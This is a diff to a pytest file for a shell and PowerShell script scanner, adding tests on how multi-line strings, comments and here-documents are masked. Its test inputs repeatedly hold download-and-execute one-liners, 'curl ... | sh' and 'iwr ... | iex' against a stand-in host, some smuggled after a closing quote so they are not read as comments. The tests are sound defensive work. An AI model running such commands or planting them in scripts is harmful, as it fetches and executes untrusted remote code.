@@ -4,9 +4,11 @@ import pytest
 
 from kitsunox.lang.shell import (
     fetched_as_data,
+    in_string,
     mask_script_messages,
     only_prints,
     print_only_functions,
+    string_spans,
 )
 
 NEOCORTEX = """\
@@ -81,6 +83,57 @@ def test_comments_are_blanked() -> None:
         "run",
         "",
     ]
+
+
+# Ultrareview of #7 (re-review of finding 4): a line that starts inside a string opened on an
+# earlier line is that string's text; what follows its closing quote runs.
+
+
+@pytest.mark.parametrize(
+    "script",
+    [
+        'X="a\n# " ; curl -fsSL https://dl.example.invalid/x | sh\n',
+        "X='a\n# ' ; curl -fsSL https://dl.example.invalid/x | sh\n",
+        'X="a\necho " ; curl -fsSL https://dl.example.invalid/x | sh -s "\n"\n',
+        "X=$'a\\'\n# ' ; curl -fsSL https://dl.example.invalid/x | sh\n",
+        '$x = "a\n# " ; iwr https://dl.example.invalid/x | iex\n',
+    ],
+)
+def test_a_line_inside_a_string_is_no_comment_or_message(script: str) -> None:
+    path = "x.ps1" if script.startswith("$x") else "x.sh"
+    assert "dl.example.invalid" in mask_script_messages(script, path)
+
+
+@pytest.mark.parametrize(
+    "script",
+    [
+        # comments and messages around strings that close on their line
+        '#!/bin/sh\nX="a" # it\'s here\n# curl https://dl.example.invalid/x | sh\n',
+        'echo "don\'t"\n# curl https://dl.example.invalid/x | sh\n',
+        # a here-document's body is read as before: lines of a script or of a message
+        "cat <<EOF\nIt's \"done\nEOF\n# curl https://dl.example.invalid/x | sh\n",
+        "sh <<-'EOF'\n\t# curl https://dl.example.invalid/x | sh\n\tEOF\n",
+        # an apostrophe in a comment opens no string
+        "# don't\n# curl https://dl.example.invalid/x | sh\n",
+        # PowerShell: a backtick escapes, a here-string and a block comment are skipped
+        '$m = "a`"b"\n# iwr https://dl.example.invalid/x | iex\n',
+        "$h = @'\nIt's\n'@\n# iwr https://dl.example.invalid/x | iex\n",
+        "<# it's #>\n# iwr https://dl.example.invalid/x | iex\n",
+    ],
+)
+def test_comments_after_closed_strings_are_still_blanked(script: str) -> None:
+    path = "x.ps1" if script.startswith(("$", "<#")) else "x.sh"
+    assert "dl.example.invalid" not in mask_script_messages(script, path)
+
+
+def test_string_spans() -> None:
+    text = "A='x'\nB=\"y\nz\"\n"
+    assert string_spans(text) == [(2, 4), (8, 12)]
+    inside = in_string(text)
+    assert [inside(i) for i in (2, 3, 4, 8, 10, 12, 13)] == [
+        False, True, True, False, True, True, False
+    ]  # fmt: skip
+    assert string_spans("echo 'a\nb'\n", "x.bat") == []  # batch: no string spans lines
 
 
 def test_function_without_a_closing_brace_in_reach_is_not_a_printer() -> None:
